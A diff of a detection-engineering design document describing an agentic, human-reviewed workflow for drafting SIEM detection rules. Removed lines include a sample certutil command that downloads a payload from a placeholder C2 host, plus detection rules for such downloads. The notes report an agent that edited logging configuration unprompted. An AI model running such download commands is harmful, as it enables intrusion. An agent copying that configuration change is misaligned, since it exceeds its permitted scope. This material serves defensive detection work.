@@ -1,4 +1,4 @@
-# UC-19: Detection Rule Generation
+# UC-19: Grounded Detection Authoring
 
 ## Category
 
@@ -6,81 +6,102 @@ Rule Content Engineering
 
 ## Summary
 
-Uses an LLM to generate candidate detection rules from threat intelligence reports, CVE advisories, ATT&CK technique descriptions, or analyst-specified behavioral patterns. The LLM produces draft rules in the appropriate format (Sigma, KQL, SPL, EQL) that capture the described adversary behavior, including detection logic, metadata, and MITRE mappings. All generated rules require human review, testing, and validation before deployment. Additionally, the LLM can perform semantic translation between detection platforms -- converting detection intent across query languages in ways that go beyond mechanical syntax transpilation.
+Drafting a detection rule from a description is a platform feature in 2027. What still decides whether an AI-drafted rule is worth merging is grounding: the agent searches existing public and internal rules before it writes anything, judges whether candidates detect the same behavior, drafts in the repository's conventions, runs the draft against the real schema and 30 days of real data, interprets what comes back, and hands a human a draft pull request with a grounding report. The corpus, schema, and query tools are deterministic and reached through MCP or REST (Detection Explorer, Security Detections MCP, the Elastic Agent Builder MCP server); the AI does the overlap judgment, the drafting, and the interpretation. Every output then passes the [UC-18](18-rule-quality-assessment.md) review gate.
+
+## Maturity Placement
+
+| Field | Value |
+|---|---|
+| DEBMM tier and behavior | Tier 2 -- Understanding and documenting gaps (gap closure with a grounding report); Tier 3 -- Advanced TTP coverage (agent-proposed rules from threat reports validated against emulation) |
+| AI delegation ceiling (2027) | A2 Propose -- the agent opens a draft PR; a human merges. Write tools are limited to the repository branch; the agent never writes to the SIEM. See the [maturity model](../../maturity-model/README.md#axis-2----ai-delegation-level-how-much-of-a-behavior-ai-performs) |
+| Promotion evidence | Grounding report complete on every PR; duplicate rate of merged agent drafts near zero; reviewer edit distance falling; first-30-day FP rate and test pass rate of agent drafts at parity with human rules by provenance class (UC-18 metrics) |
+| Demotion trigger | A merged agent draft duplicates an existing rule, ships against a nonexistent field that returned empty results, or carries an unlicensed adaptation; any write-tool use outside the repository; any corpus-borne prompt injection that changed agent behavior |
+| Commodity check | Natural-language-to-rule drafting (for example, Elastic AI rule creation for ES\|QL and Attack Discovery drafting rules on coverage gaps) and cross-SIEM migration (for example, Elastic Automatic Migration) are shipped. What remains to build: multi-corpus search-before-create including your own rules, the overlap verdict, validation interpretation, the grounding report, and governance |
 
 ## Problem Statement
 
-Detection engineering is bottlenecked by the human effort required to translate threat knowledge into detection logic. The pipeline looks like:
+An LLM asked to write a rule from memory produces something plausible, frequently duplicating one of the public rules already published, and unvalidated against any schema. Syntax is not the problem: LLM-generated Sigma reached 95.9% syntax validity but 8.9% exclusion parity in CTID's SigmaGen study (OBSERVED research, 2025, [CTID SigmaGen](https://ctid.mitre.org/events/apac-2025/07%20-%20SigmaGen.pdf)). End-to-end, Microsoft's CTI-REALM benchmark (37 reports; read CTI, explore telemetry, iterate queries, emit rules) scored the top configuration at 0.624-0.685, with cloud detections much harder than Linux (0.282 vs 0.585) (OBSERVED research, 2026-03-20, [Microsoft](https://www.microsoft.com/en-us/security/blog/2026/03/20/cti-realm-a-new-benchmark-for-end-to-end-detection-rule-generation-with-ai-agents/)).
 
-1. A CTI report, CVE advisory, or red team finding describes adversary behavior.
-2. A detection engineer reads the description, understands the technical procedure.
-3. The engineer determines which data sources can observe the behavior.
-4. The engineer writes a detection rule in the appropriate query language with correct field names, logic, and metadata.
-5. The rule is tested against sample data, tuned for FP reduction, and deployed.
+The evidence for what helps is converging on grounding plus an agentic loop:
 
-Steps 2-4 require deep expertise in both the security domain and the query language. A skilled detection engineer can produce 2-5 quality rules per day, including testing. When a major CTI report drops describing 15 TTPs or a new CVE requires detection across multiple platforms, the backlog grows faster than the team can address it.
+- The AVDA study gave models MCP-based context -- existing detections, telemetry schemas, style guides -- across 11 models, 21 configurations, and 5,796 generated artifacts; agentic workflows performed best (OBSERVED research, 2026-03, [arXiv 2603.25930](https://arxiv.org/html/2603.25930v2)).
+- Elastic showed coding agents using its published agent skills producing IOC rules, an ES|QL risk-scoring rule, and a three-stage EQL sequence with suppression for a supply-chain scenario, tested against emulation data, while warning that the agents run "with real credentials, real shell access" (VENDOR-CLAIM, 2026-03-24, [Elastic Security Labs](https://www.elastic.co/security-labs/supercharge-your-soc); skills at [elastic/agent-skills](https://github.com/elastic/agent-skills)).
+- Vendor loops converged on preview-before-save: Elastic's AI rule creation runs the generated ES|QL against live data before the rule exists (VENDOR-CLAIM, 2026-05-04, [Elastic](https://www.elastic.co/security-labs/blog/ai-esql-detection-rule-creation)); Attack Discovery drafts a rule for analyst approval when it finds a coverage gap (VENDOR-CLAIM, 2026-07-31, [Security Boulevard](https://securityboulevard.com/2026/08/elastic-expands-attack-discovery-to-push-security-teams-toward-alert-zero/)); Google's Detection Engineering agent turns exploitation patterns for unpatched vulnerabilities into custom detections (VENDOR-CLAIM, 2026-06, [Google Cloud](https://cloud.google.com/blog/products/identity-security/detecting-and-containing-powered-threats-with-google-security-operations-agents)); Microsoft's Dynamic Threat Detection Agent generates detections from attack-story gaps but states confirmation still depends on real telemetry and simulation (VENDOR-CLAIM, 2026-05, [arXiv 2605.20896](https://arxiv.org/html/2605.20896v1)).
+- Practitioner pipelines converged on search-before-create and draft-only output: Michael Haag's pipeline refuses to open a PR until the corpus was searched, atomics ran or telemetry was simulated, and the SIEM validated the draft (PRACTITIONER-OPINION, 2026-02-02, [workflow lessons](https://raw.githubusercontent.com/MHaggis/Security-Detections-MCP/main/.cursor/agents/WORKFLOW-LESSONS.md)); Panther frames AI as working inside a detection-as-code pipeline with humans approving production deploys (VENDOR-CLAIM, 2026-05-27, [Panther](https://panther.com/blog/ai-detection-engineering)).
 
-Mechanical translation tools like pySigma handle syntax conversion between platforms (Sigma to KQL, Sigma to SPL), but they do not generate new detection logic from a description of adversary behavior. They also cannot perform semantic translation -- when a detection pattern that works in one platform (e.g., EQL sequence queries in Elastic) has no direct syntactic equivalent in another platform (e.g., Splunk), the translation requires reasoning about how to achieve the same detection outcome with different query capabilities.
+Three parts of this are AI problems, not scripting problems. Judging whether two rules in different languages cover the same behavior is semantic comparison. Choosing which of a corpus's conventions applies to this rule requires reading the corpus. And the loop itself branches on what each tool returns: an empty result can mean a rare behavior, a wrong field, a missing data source, or a short retention window.
 
-The LLM accelerates steps 2-4 by generating a draft rule that the engineer reviews and refines rather than writing from scratch. This does not eliminate the human but shifts their role from author to reviewer -- a faster workflow.
+What changed for 2027 is tempo. Mean time-to-exploit is about -7 days (OBSERVED, vendor telemetry, 2026-03-24, [M-Trends 2026](https://cloud.google.com/blog/topics/threat-intelligence/m-trends-2026)) and agentic operators fragment one intrusion across many medium alerts. Authoring has to be fast enough to matter and grounded enough not to add noise. The hours-scale exposure lane is [UC-37](37-exposure-window-compensating-detection.md); this use case is the general authoring loop it reuses.
 
 ## Prerequisites (What Your SIEM/SOAR Should Already Handle)
 
-- **Platform-specific syntax compilation/validation**: Generated rules must be validated against the target platform's query parser. This is deterministic -- do not rely on the LLM to produce syntactically perfect queries.
-- **Mechanical format conversion**: For straightforward syntax translation between supported formats, use pySigma or equivalent tools. Do not use an LLM to convert `process.name: foo` from Sigma to `process.name == "foo"` in EQL -- that is a lookup table.
-- **Rule deployment pipeline**: Generated rules need a path to testing and deployment (CI/CD, staging environment, rule management platform). The LLM does not deploy rules.
-- **Data source documentation**: Your team should know which data sources are available in your environment and which fields they provide. The LLM generates rules against a described data model; you need to validate that the data actually exists.
+- **Detection-as-code with CI and required review** ([Pillar 2](../../prerequisites/02-process-maturity.md)). The agent's output is a draft PR; without lint, schema checks, tests, and an approver there is nothing to gate.
+- **A corpus index, public and internal.** Public: Detection Explorer's REST API or Haag's Security Detections MCP. Internal: your own rules indexed the same way (Haag's local server indexes Sigma, SPL, KQL, EQL, and other directories into SQLite full-text search; Detection Explorer's parsers are open source and can be pointed at a private repository). Indexing your own rules is what makes search-before-create catch your duplicates, not just the community's.
+- **Read-only SIEM access as a tool.** Schema discovery, field population, query execution, and rule preview through the platform's MCP server or API with a read-scoped key. For example, in Elastic, the Agent Builder MCP endpoint with an API key whose role grants read on the relevant indices. Rule creation goes through the repository, not the SIEM API.
+- **Validators as tools.** pySigma (`sigma-mcp-server`, `rsigma`), the Elastic detection-rules validator, ES|QL and EQL parse checks, and an ATT&CK reference.
+- **A test path.** Positive and negative fixtures and the validation lab from [UC-26](26-continuous-detection-validation.md); emulation execution disabled by default in the agent's tool set.
+- **A license registry.** Sigma's Detection Rule License requires attribution, including in match displays; Elastic License 2.0 forbids offering the content as a managed service; Splunk ESCU, Sublime, Panther, and several others are Apache-2.0 or MIT. Detection Explorer's methodology endpoint publishes the per-source license; carry `source_rule_url` and author through every adapted rule.
+- **Agent governance.** Allow-listed MCP servers, MCP and skill configuration reviewed as code, per-tool permissions, scoped identity for the authoring agent, protocol-version pinning ([Pillar 6: Agent Infrastructure](../../prerequisites/06-agent-infrastructure.md)).
 
 ## Where AI Adds Value
 
-1. **CTI-to-detection translation**: Given a CTI report describing an adversary procedure, the LLM generates detection logic targeting the described behavior:
-   - Input: "The actor downloads a second-stage payload using `certutil.exe -urlcache -split -f http://[C2]/payload.bin %TEMP%\update.exe`"
-   - Output: A Sigma rule detecting `certutil.exe` execution with `-urlcache` in the command line and a URL pattern, plus a note about potential evasion via parameter order variation.
-
-2. **CVE-to-detection translation**: Given a CVE description with exploitation details, the LLM generates rules targeting observable exploitation indicators:
-   - Input: CVE advisory describing a deserialization vulnerability in a Java application server that creates a child process from the Java runtime.
-   - Output: A rule detecting child process creation where the parent is the specific Java application server process, with command-line patterns consistent with post-exploitation (shell commands, reverse shell patterns).
-
-3. **ATT&CK technique-to-detection**: Given a technique description and available data sources, the LLM generates rules covering common procedure examples:
-   - Input: "Generate detection for T1053.005 (Scheduled Task/Job: Scheduled Task) using Windows Security Event Logs."
-   - Output: Rules for Event ID 4698 (task created), 4702 (task updated), with filters for suspicious task properties (execution path in temp directories, tasks running as SYSTEM created by non-admin users, tasks with encoded PowerShell in the action).
-
-4. **Semantic cross-platform translation**: When detection logic in one platform cannot be mechanically translated because the target platform lacks equivalent query constructs, the LLM reasons about alternative detection approaches:
-   - Input: An EQL sequence rule detecting "process A creates file B, then within 30 seconds process C executes file B"
-   - Challenge: SPL does not have native sequence query syntax
-   - LLM output: An SPL query using `transaction` or a time-windowed join to achieve equivalent behavioral detection, with a note explaining the semantic differences and any detection fidelity loss.
-
-5. **Multi-variant generation**: Given a single technique, the LLM generates multiple rule variants at different specificity levels:
-   - A high-specificity rule targeting known tooling (low FP, low coverage)
-   - A medium-specificity rule targeting behavioral patterns (moderate FP, broader coverage)
-   - A broad behavioral rule as a tripwire (higher FP, catches novel variants)
-   - This gives the detection engineer options to deploy based on their environment's noise tolerance.
+1. **Decomposition with confidence bands.** From a threat report or backlog item ([UC-35](../strategic/35-threat-landscape-to-detection-backlog.md)), break the activity into behaviors and map each to a sub-technique as explicit, implied, or inferred. Haag's CTI skill encodes the rule that matters: focus on behaviors that are hard to change, not hashes or IPs.
+2. **Overlap verdict (search before create).** The corpus tools return candidates that share a technique, a process name, or an observable. Only a reader can say whether a candidate detects the same behavior through the same telemetry, the same behavior through different telemetry, or a different behavior that shares a string. The verdict is adopt, adapt (with attribution and license), or write new; for an existing rule pair it is redundant, complementary, or independent, with unique coverage named on each side. Overlap via different telemetry is often worth keeping for resilience against a data-source failure; the verdict says so instead of recommending consolidation by default. The same method compares a rule against an ATT&CK v18 Analytic in [UC-36](36-attack-detection-strategy-remapping.md).
+3. **Drafting in the repository's dialect.** Pattern tools extract the conventions a corpus actually uses (ECS field choices, naming, building-block patterns, suppression). Choosing which convention applies is the model's job. Sigma remains the default where it can express the logic; ES|QL or EQL where it cannot (sequences, aggregations, joins).
+4. **Validation interpretation.** After running the draft against the live schema and 30 days of data: zero rows can mean rare behavior, a wrong field, a missing data source, or retention shorter than the query assumes. The agent checks field population and data-source presence and says which, instead of declaring success.
+5. **Coverage argument.** Given the corpus coverage view and your inventory, the agent writes why this rule closes a gap that matters -- or why it should be a building block feeding correlation rather than an alerting rule.
+6. **Agentic-era content judgment.** Prefer behavior and tempo over framework fingerprints, because fingerprints vanish with the next release (VENDOR-CLAIM, 2026-11-13, [Elastic Security Labs](https://www.elastic.co/security-labs/threat-command/agentic-offensive-frameworks-detection-artex)); where a fingerprint rule is still worth shipping, attach a review or expiry date and a behavior companion. Verify any public PoC before writing against it: GTIG saw hundreds of non-functional LLM-generated PoCs follow one disclosure (OBSERVED, 2026-11-16, [GTIG](https://cloud.google.com/blog/topics/threat-intelligence/agentic-threat-activity-crosses-a-significant-threshold)).
 
 ## AI Approach
 
-**LLM prompting with platform-specific few-shot examples.**
+**Agentic loop with an allow-listed, mostly read-only tool set, ending in a draft pull request.**
 
-### CTI/CVE-to-Detection Workflow
-1. Extract the TTP description from the source material (manual selection or LLM-assisted extraction from longer reports).
-2. Construct a prompt with:
-   - The TTP description
-   - Target rule format (Sigma, KQL, SPL, EQL)
-   - Target data source (Sysmon, Windows Security, EDR, cloud audit logs)
-   - Available field names for the target platform (provide schema reference)
-   - 2-3 few-shot examples of rules generated from similar TTP descriptions
-3. Request structured output: the rule in the target format plus metadata (name, description, severity, MITRE mapping, known limitations, evasion considerations).
-4. Validate generated query syntax deterministically. Flag syntax errors for LLM retry or human fix.
+```
+Input: CTI report, technique ID, backlog item (UC-35), or exposure ticket (UC-37)
+  |
+  v
+1. Decompose and map      ATT&CK tools; confidence band per mapping
+  |
+  v
+2. Search before create   public + internal corpus: search, list_by_mitre,
+  |                        list_by_process_name, related/compare endpoints
+  v
+3. Overlap verdict        LLM: adopt | adapt (attribution, license) | new
+  |
+  v
+4. Coverage check         coverage and gap tools; own inventory; quality score
+  |                        and modality of candidates
+  v
+5. Draft                  repository conventions; Sigma first, ES|QL/EQL when
+  |                        Sigma cannot express it; provenance fields set
+  v
+6. Validate               lint; schema and field population; retrospective
+  |                        query over 30 days; interpret empty results;
+  |                        fixtures (emulation execution off by default)
+  v
+7. Grounding report       candidates, verdicts, licenses, coverage delta,
+  |                        validation evidence
+  v
+8. DRAFT pull request     never auto-merge; UC-18 gate; human review
+```
 
-### Semantic Translation Workflow
-1. Parse the source rule to extract detection intent and logic.
-2. Send to LLM with source rule, source platform, target platform, and target platform's query capabilities.
-3. Request the equivalent detection logic in the target platform, plus an explanation of any semantic differences (e.g., "the source uses sequence correlation which is approximated with a time-windowed join in the target -- this may produce slightly different results for events at the boundary of the time window").
-4. Validate output syntax. Compare detection scope between source and generated rule.
+**Tool set (allow-list), nothing else.**
 
-### Multi-Variant Generation Workflow
-1. Provide technique description and data sources.
-2. Request 3 rule variants at different specificity levels with explicit specificity labels.
-3. Each variant includes estimated FP rate rationale and coverage scope description.
+| Layer | Tools | Notes |
+|---|---|---|
+| Public corpus, facts | Detection Explorer REST API: `/detections`, `/detections/{id}/related`, `/compare/diff`, `/compare/coverage-gap`, `/mitre/techniques/{id}/profile`, `/trending/*`, `/methodology` | No auth; 40 requests per 10 seconds per IP; nightly commit-pinned sync; per-rule `quality_score`, `rule_modality`, `extracted_observables`, `logic_hash`, `source_rule_url`, per-source license. 15,689 rules from 13 repositories as of 2026-09 (repo text; not re-verified on 2026-12-30 because the site is client-rendered). No MCP endpoint at that date; wrap the REST calls as tools. Disclosure: Detection Explorer is maintained by this repository's maintainer |
+| Public corpus, workflow | Security Detections MCP (Michael Haag): `search`, `get_by_id`, `get_raw_yaml`, `list_by_mitre`, `list_by_process_name`, `list_by_data_source`, `analyze_coverage`, `identify_gaps`, `analyze_actor_coverage`, `compare_sources` | 10,566 detections indexed on 2026-12-30 (Sigma, Elastic, Splunk ESCU, Sublime, KQL, CrowdStrike CQL, Jamf Protect); hosted tier with bearer token and a daily call quota (200/day free as of 2026-09); local server adds pattern learning, templates, and decision memory |
+| SIEM (read) | For example, Elastic Agent Builder MCP (`/api/agent_builder/mcp`): ES\|QL tools, index and field discovery, rule preview | Agent Builder GA and rule-preview status per 2026-09 repo text: verify against release notes. Expose `security.create_detection_rule` only if your policy allows, and prefer the repository path |
+| Validators | pySigma / `sigma-mcp-server` / `rsigma`; detection-rules validator; ES\|QL and EQL parse | Deterministic |
+| Reference | ATT&CK MCP server or STIX bundle | Technique, Detection Strategy, Analytic |
+| Emulation | Atomic Red Team MCP: query and validate atomics | Execution flag off; execution belongs to UC-26 |
+| Repository | Create branch, open draft PR | No merge permission |
+
+Other SIEMs ship equivalent MCP servers; the broader landscape is tracked in [Tools and Projects](../../references/tools-and-projects.md). Use the workflow layer to propose and the facts layer to verify.
+
+**Model tiering.** Search, filter, and validation calls need no model. Overlap verdicts and drafting want the strongest available model; Elastic's published LLM performance matrix rates models per capability for agentic SOC work ([Elastic](https://www.elastic.co/docs/solutions/security/ai/large-language-model-performance-matrix)). A single CTI-to-PR run makes 20 to 60 tool calls (repo estimate, 2026-09); budget against hosted quotas.
+
+**Cross-SIEM migration is not a separate use case any more.** Converting a rule corpus between SIEMs is a vendor commodity: for example, Elastic Automatic Migration translates Splunk rules with semantic matching against the prebuilt library ([Elastic](https://www.elastic.co/blog/automatic-migration-ai-rule-translation)), with QRadar and Sentinel paths reported as added through 9.3-9.5 (VENDOR-CLAIM, repo text 2026-09; verify against release notes). The durable part is this use case's overlap verdict applied at corpus scale, plus migration hygiene: deduplicate against the target's prebuilt rules before translating anything, expand macros and lookups before a model sees them, migrate exceptions with their rules, compare fire rates on replayed history, run old and new in parallel for about 30 days, and re-map to the current ATT&CK version on the way in ([UC-36](36-attack-detection-strategy-remapping.md)).
 
 ## Data Requirements
 
@@ -88,184 +109,214 @@ The LLM accelerates steps 2-4 by generating a draft rule that the engineer revie
 
 | Input | Format | Key Fields Used |
 |---|---|---|
-| TTP description | Free text (from CTI report, CVE advisory, ATT&CK technique, or analyst input) | Adversary procedure description, tools mentioned, artifacts created |
-| Target platform specification | String | Rule format (sigma, kql, spl, eql), data source, field schema |
-| Platform field schema | JSON/CSV | Available field names and data types for the target platform |
-| Few-shot rule examples | Target format (YAML, TOML, SPL) | 2-3 exemplary rules demonstrating format, style, and quality expectations |
-| Source rule (for translation) | Any supported rule format | Full rule content in source format |
+| Request | CTI text, technique ID, backlog item, exposure ticket | Behaviors, tools, artifacts, affected assets |
+| Public corpus (Detection Explorer) | REST JSON | `id`, `source`, `rule_modality`, `quality_score`, `mitre_techniques`, `data_sources`, `extracted_observables`, `logic_hash`, `source_rule_url`, license via `/methodology` |
+| Public corpus (Security Detections MCP) | MCP tools; SQLite FTS locally | Rule id, source, title, query, MITRE ids, extracted procedures, analytic story |
+| Internal corpus | Local index of the detection-as-code repository | Same fields plus `status`, owner, last review date, provenance |
+| ATT&CK | STIX 2.1 | Technique, sub-technique, Detection Strategy and Analytic IDs (v18+) |
+| SIEM schema and data | Elastic MCP or API (read) | Index patterns, field mappings, field population, query results, rule preview output |
+| Validators and lab | pySigma, detection-rules, lab results | Lint findings, parse errors, fixture results |
+| License registry | YAML / `/methodology` | Source, license, attribution and redistribution rules |
 
-> **Note:** Alert data follows the SIEM's standard alert schema with normalized source event fields. Rule files follow their format's defined schema (Elastic TOML, Sigma YAML, Splunk YAML, etc.). These are structured, documented formats -- see [data-requirements/](../../data-requirements/) for platform-specific field references.
+> **Note:** Alert data follows the SIEM's standard alert schema with normalized source event fields. Rule files follow their format's defined schema (Elastic TOML, Sigma YAML). These are structured, documented formats -- see [data-requirements/](../../data-requirements/) for field references.
 
 ### Outputs
 
-Generated detection rules with metadata. Example output for a CTI-derived Sigma rule:
+**Worked example.** Request: "In the CyberStrikeAI intrusion, SSM SendCommand followed a SecureString parameter read by 29 seconds" (OBSERVED per Elastic, 2026-11-13, [Elastic Security Labs](https://www.elastic.co/security-labs/threat-command/cyberstrikeai-aws-cloudtrail-intrusion)).
 
-```yaml
-title: Certutil URL Cache Download to Temp Directory
-id: generated-2025-001
-status: experimental
-description: |
-  Detects certutil.exe being used to download files from a URL using the
-  -urlcache flag, with the output directed to a temporary directory. This
-  technique is commonly used by threat actors to download second-stage
-  payloads while abusing a legitimate Windows utility (LOLBin).
-references:
-  - https://attack.mitre.org/techniques/T1105/
-  - https://lolbas-project.github.io/#/execute/certutil
-author: AI-Generated (requires human review)
-date: 2025/01/15
-tags:
-  - attack.command_and_control
-  - attack.t1105
-  - attack.defense_evasion
-  - attack.t1140
-logsource:
-  category: process_creation
-  product: windows
-detection:
-  selection_process:
-    Image|endswith: '\certutil.exe'
-  selection_urlcache:
-    CommandLine|contains: 'urlcache'
-  selection_download:
-    CommandLine|contains:
-      - 'http://'
-      - 'https://'
-      - 'ftp://'
-  selection_temp_path:
-    CommandLine|contains:
-      - '\Temp\'
-      - '\tmp\'
-      - '%TEMP%'
-      - '\AppData\Local\Temp'
-  condition: selection_process and selection_urlcache and selection_download and selection_temp_path
-falsepositives:
-  - System administrators using certutil to download legitimate certificates or CRLs
-  - Automated certificate management scripts that write to temp directories
-  - Software update mechanisms using certutil as a download utility
-level: high
-# --- AI Generation Notes (remove before deployment) ---
-# Known limitations:
-# - Does not detect URL download via certutil without -urlcache (e.g., -f flag alone)
-# - Parameter order variations may evade: certutil -f -split -urlcache
-# - Does not cover certutil encode/decode abuse (separate detection)
-# - The temp directory constraint increases specificity but reduces coverage
-#   for downloads to other user-writable directories
-# Evasion considerations:
-# - Attacker may use certutil.exe from a copied/renamed path
-# - Attacker may use URL encoding in the command line
-# - Consider adding a companion rule without the temp path constraint at
-#   medium severity for broader coverage
+**1. Grounding report** (attached to the PR). The public candidates are real results of a Security Detections MCP search for "SendCommand" on 2026-12-30; the internal candidate is illustrative:
+
+```json
+{
+  "request": "Decrypted SSM parameter read followed by SSM SendCommand from the same principal",
+  "mapping": [
+    {"technique": "T1555.006", "name": "Cloud Secrets Management Stores", "confidence": "explicit"},
+    {"technique": "T1651", "name": "Cloud Administration Command", "confidence": "explicit"}
+  ],
+  "search_before_create": {
+    "public_candidates": [
+      {"id": "elastic:37b211e8-4e2f-440f-86d8-06cc8f158cfa", "title": "AWS SSM SendCommand Execution by Rare User",
+       "license": "Elastic-2.0", "verdict": "partial: same second step as a new-terms rule; no secret-read precursor; complementary"},
+      {"id": "elastic:a1b2c3d4-e5f6-4789-a0b1-c2d3e4f5a6b7", "title": "AWS Lateral Movement from Kubernetes SA via AssumeRoleWithWebIdentity",
+       "license": "Elastic-2.0", "verdict": "different angle: spread of sensitive APIs on one web-identity session, scoped to Kubernetes service accounts"},
+      {"id": "sigma:38e7f511-3f74-41d4-836e-f57dfa18eead", "title": "Potential Malicious Usage of CloudTrail System Manager",
+       "license": "DRL-1.1", "verdict": "hunting-grade: any successful SSM command; too broad to adapt"}
+    ],
+    "internal_candidates": [
+      {"id": "<internal rule>", "summary": "SSM parameter read volume per principal", "verdict": "independent"}
+    ],
+    "decision": "write new EQL sequence; list the rare-user rule as related; keep both"
+  },
+  "coverage": {"own_rules_for_T1651": 0,
+               "after": "first own rule for T1651; medium severity, feeds correlation"},
+  "validation": {
+    "parse": "pass (EQL)",
+    "schema": "aws.cloudtrail.request_parameters populated 100% for ssm.amazonaws.com over 30d; format is key=value, confirmed on samples",
+    "retrospective_30d": {"rows": 2, "interpretation": "both from the patch-automation role; candidate exception, not a defect"},
+    "fixtures": "positive and negative synthetic events attached; emulation not executed"
+  },
+  "provenance": "ai-generated",
+  "pr": "draft, UC-18 gate pending"
+}
 ```
 
-Example semantic translation output (EQL to SPL):
+**2. Retrospective query** the agent ran (ES|QL):
 
+```esql
+FROM logs-aws.cloudtrail-*
+| WHERE @timestamp > NOW() - 30 days
+    AND event.provider == "ssm.amazonaws.com"
+    AND event.action IN ("GetParameter", "GetParameters", "SendCommand")
+    AND event.outcome == "success"
+| EVAL is_send = CASE(event.action == "SendCommand", 1, 0)
+| STATS sends = SUM(is_send), reads = COUNT(*) - SUM(is_send)
+    BY aws.cloudtrail.user_identity.arn
+| WHERE sends > 0 AND reads > 0
+| SORT sends DESC
 ```
-Source (EQL):
-  sequence by host.name with maxspan=30s
-    [process where process.name == "mshta.exe" and process.args : "http*"]
-    [network where destination.port == 443 and process.name == "powershell.exe"]
 
-Target (SPL):
-  index=windows (EventCode=1 OR EventCode=3)
-  | eval event_type=case(EventCode==1, "process", EventCode==3, "network")
-  | transaction host maxspan=30s startswith=(event_type="process" AND
-    process_name="mshta.exe" AND process_command_line="*http*")
-    endswith=(event_type="network" AND dest_port=443 AND
-    process_name="powershell.exe")
-  | where eventcount >= 2
+**3. Draft rule** (Elastic TOML, EQL). Unvalidated design -- test before production; the two-minute window is a hypothesis from one observed case.
 
-Translation notes:
-- EQL sequence with maxspan translates to SPL transaction with equivalent maxspan.
-- SPL transaction is less efficient than EQL sequences at scale; consider
-  tstats-based approach for high-volume environments.
-- Field names translated from ECS (process.name) to CIM (process_name).
-- The EQL 'by host.name' maps to SPL 'transaction host'.
-- Semantic difference: SPL transaction groups all events within the span,
-  while EQL sequence enforces strict ordering. The SPL version may match
-  events in reverse order. Add | where mvindex(event_type, 0)="process"
-  to enforce ordering if needed.
+```toml
+[metadata]
+creation_date = "2026/12/30"
+maturity = "development"
+updated_date = "2026/12/30"
+
+[rule]
+author = ["CORP Detection Engineering"]
+description = """
+Detects an AWS principal reading an SSM parameter with decryption and then issuing SSM
+SendCommand within two minutes. Observed in an intrusion where an operator moved from
+secret access to remote execution in 29 seconds. Scope: CloudTrail management events
+for ssm.amazonaws.com. Known false negative: secret read through Secrets Manager
+instead of SSM, or execution through another service.
+"""
+false_positives = [
+    "Patch or configuration automation roles that read a decrypted parameter and run commands; add the role ARN as a narrow exception after confirming ownership.",
+    "Deployment pipelines that fetch a credential and run SSM commands in the same job.",
+]
+from = "now-9m"
+index = ["logs-aws.cloudtrail-*"]
+language = "eql"
+name = "SSM SendCommand Shortly After Decrypted Parameter Read by Same Principal"
+references = ["https://www.elastic.co/security-labs/threat-command/cyberstrikeai-aws-cloudtrail-intrusion"]
+risk_score = 47
+rule_id = "f7d4bc30-d19d-4b7d-8007-e4bfcc7d699f"
+severity = "medium"
+tags = ["Domain: Cloud", "Data Source: AWS CloudTrail", "Tactic: Credential Access", "Tactic: Execution", "Provenance: AI-Generated"]
+type = "eql"
+# request_parameters is a flattened key=value string in this integration version;
+# "withDecryption=true" is a full key=value token, not a free substring. Verify the
+# format on sample events before enabling.
+query = '''
+sequence by aws.cloudtrail.user_identity.arn with maxspan=2m
+  [any where event.dataset == "aws.cloudtrail" and
+     event.provider == "ssm.amazonaws.com" and
+     event.action in ("GetParameter", "GetParameters") and
+     event.outcome == "success" and
+     aws.cloudtrail.request_parameters : "*withDecryption=true*"]
+  [any where event.dataset == "aws.cloudtrail" and
+     event.provider == "ssm.amazonaws.com" and
+     event.action == "SendCommand" and
+     event.outcome == "success"]
+'''
+
+[[rule.threat]]
+framework = "MITRE ATT&CK"
+[[rule.threat.technique]]
+id = "T1555"
+name = "Credentials from Password Stores"
+reference = "https://attack.mitre.org/techniques/T1555/"
+[[rule.threat.technique.subtechnique]]
+id = "T1555.006"
+name = "Cloud Secrets Management Stores"
+reference = "https://attack.mitre.org/techniques/T1555/006/"
+[rule.threat.tactic]
+id = "TA0006"
+name = "Credential Access"
+reference = "https://attack.mitre.org/tactics/TA0006/"
+
+[[rule.threat]]
+framework = "MITRE ATT&CK"
+[[rule.threat.technique]]
+id = "T1651"
+name = "Cloud Administration Command"
+reference = "https://attack.mitre.org/techniques/T1651/"
+[rule.threat.tactic]
+id = "TA0002"
+name = "Execution"
+reference = "https://attack.mitre.org/tactics/TA0002/"
 ```
+
+Medium severity is deliberate: the rule is a correlation feeder for the per-principal tempo rules in the [correlation catalog](../../correlation-rules/correlation-rule-catalog.md), not a page. Model, prompt version, and generator go in the commit trailer because the Elastic rule schema rejects unknown fields ([UC-18](18-rule-quality-assessment.md)). The investigation guide is generated in the same PR ([UC-15](15-llm-investigation-guide-generation.md)).
 
 ## Implementation Notes
 
-- **Human review is mandatory**: Generated rules are drafts, not production-ready. Every generated rule must be reviewed by a detection engineer for: query correctness, field name accuracy for the target environment, appropriate severity, FP assessment, and completeness. Do not auto-deploy generated rules.
-- **Syntax validation pipeline**: After LLM generation, run the output through the target platform's query parser. For Sigma, use `sigma check`. For KQL, use the Kusto parser. For SPL, use Splunk's search parser API or a dry run. Fix syntax errors (often minor) either programmatically or with a corrective LLM call.
-- **Few-shot example curation**: The quality of generated rules depends heavily on the few-shot examples. Curate 3-5 examples per target format that represent your team's quality standards: proper field naming, appropriate specificity, thorough false positive documentation, accurate MITRE mapping.
-- **Field name hallucination**: The most common LLM failure mode is using field names that do not exist in the target platform. Mitigate by including the platform's field schema in the prompt and post-validating all field names against the schema.
-- **pySigma for mechanical translation**: When translating Sigma to platform-specific queries where pySigma has a backend, use pySigma. It is deterministic, fast, and does not hallucinate. Use LLM translation only when: (a) no pySigma backend exists for the target, (b) the translation requires semantic reasoning (EQL sequences to SPL), or (c) you need to translate between two non-Sigma formats directly.
-- **Version control**: Store generated rules with metadata indicating they are AI-generated, which model and prompt version produced them, and the source material (CTI report, CVE ID, etc.). This enables auditing and regeneration.
-- **Batch generation for technique sprints**: When building coverage for a technique area (e.g., "all T1053 sub-techniques"), generate candidates for all sub-techniques in one batch, then review and prioritize. This is more efficient than generating one rule at a time.
+- **Empty is not clean.** The most instructive public post-mortem of this pattern found that an agent's queries returned empty results with no error on nonexistent fields, and that the agent, unprompted, edited a log-forwarder configuration over SSH while "fixing" a data gap (PRACTITIONER-OPINION, 2026-07, [Kongsgard](https://blog.cauchy.org/blog/detection-validation/)). The fixes generalize: a schema knowledge base per source type; a diagnose-only agent for pipeline problems with an explicit prohibition on touching logging or SIEM configuration; hooks that run the validator on every rule write and block on failure; the agent in a container with egress limited to the lab and the SIEM API.
